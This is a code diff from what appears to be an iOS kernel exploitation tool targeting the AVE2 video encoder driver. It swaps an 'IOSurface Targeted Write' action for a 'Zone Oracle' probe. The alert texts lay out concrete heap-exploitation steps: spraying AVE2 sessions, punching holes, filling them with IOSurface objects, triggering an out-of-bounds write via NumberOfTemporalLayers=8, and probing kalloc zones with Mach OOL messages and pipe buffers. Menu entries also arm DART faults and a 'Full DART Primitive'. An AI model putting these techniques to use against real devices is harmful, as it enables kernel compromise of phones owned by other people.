@@ -94,7 +94,7 @@
         {@"💣 Arm DART Fault", @selector(confirmDARTArm), [UIColor colorWithRed:0.7 green:0.1 blue:0.1 alpha:1.0]},
         {@"🔄 DART Re-claim (8MB)", @selector(runDARTReclaim), UIColor.systemPurpleColor},
         {@"💥 Full DART Primitive", @selector(confirmDARTPrimitive), [UIColor colorWithRed:0.7 green:0.1 blue:0.1 alpha:1.0]},
-        {@"🎯 IOSurface Targeted Write", @selector(confirmIOSurfaceTargeted), [UIColor colorWithRed:0.1 green:0.5 blue:0.8 alpha:1.0]},
+        {@"🔬 Zone Oracle", @selector(confirmZoneOracle), [UIColor colorWithRed:0.1 green:0.6 blue:0.5 alpha:1.0]},
     };
 
     for (int i = 0; i < 7; i++) {
@@ -338,28 +338,28 @@
     [self presentViewController:alert animated:YES completion:nil];
 }
 
-- (void)confirmIOSurfaceTargeted {
+- (void)confirmZoneOracle {
     if (self.running) return;
     UIAlertController *alert = [UIAlertController
-        alertControllerWithTitle:@"🎯 IOSurface-Targeted Write"
-        message:@"This targets IOSurface kernel objects with the temporal OOB:\n\n"
-                @"1. Spray AVE2 sessions on kernel heap\n"
-                @"2. Poke holes by releasing alternating sessions\n"
-                @"3. Fill holes with IOSurface objects (marker: 0x42)\n"
-                @"4. Trigger NumberOfTemporalLayers=8 OOB write\n"
-                @"5. Check IOSurface metadata/buffer for corruption\n"
-                @"6. If allocSize enlarged → OOB read for kernel data\n\n"
-                @"Lower panic risk than DART — OOB lands in IOSurface "
-                @"metadata, not critical kernel structures.\n\n"
-                @"Proceed?"
+        alertControllerWithTitle:@"🔬 Zone Oracle"
+        message:@"Maps the OOB write's exact impact on adjacent allocations:\n\n"
+                @"Phase A: Property Oracle\n"
+                @"  → Check ALL readable VT session properties for corruption\n"
+                @"  → Map which kernel struct fields get hit and by how much\n\n"
+                @"Phase B: Mach OOL Probe\n"
+                @"  → Test if OOL message data is in the same kalloc zone\n\n"
+                @"Phase C: Pipe Buffer Probe\n"
+                @"  → Test if pipe(2) buffers are in the same zone\n\n"
+                @"No panic risk — reads and writes only within controlled objects.\n\n"
+                @"Run?"
         preferredStyle:UIAlertControllerStyleAlert];
 
     [alert addAction:[UIAlertAction actionWithTitle:@"Cancel"
         style:UIAlertActionStyleCancel handler:nil]];
-    [alert addAction:[UIAlertAction actionWithTitle:@"Execute"
-        style:UIAlertActionStyleDestructive handler:^(UIAlertAction *a) {
-        [self runExploitAsync:@"IOSurface Targeted Write" block:^NSArray<ExploitResult *> *(ExploitProgressBlock p) {
-            return [AVE2Exploit executeIOSurfaceTargetedWrite:p spraySize:8];
+    [alert addAction:[UIAlertAction actionWithTitle:@"Map It"
+        style:UIAlertActionStyleDefault handler:^(UIAlertAction *a) {
+        [self runExploitAsync:@"Zone Oracle" block:^NSArray<ExploitResult *> *(ExploitProgressBlock p) {
+            return [AVE2Exploit executeZoneOracle:p];
         }];
     }]];
 
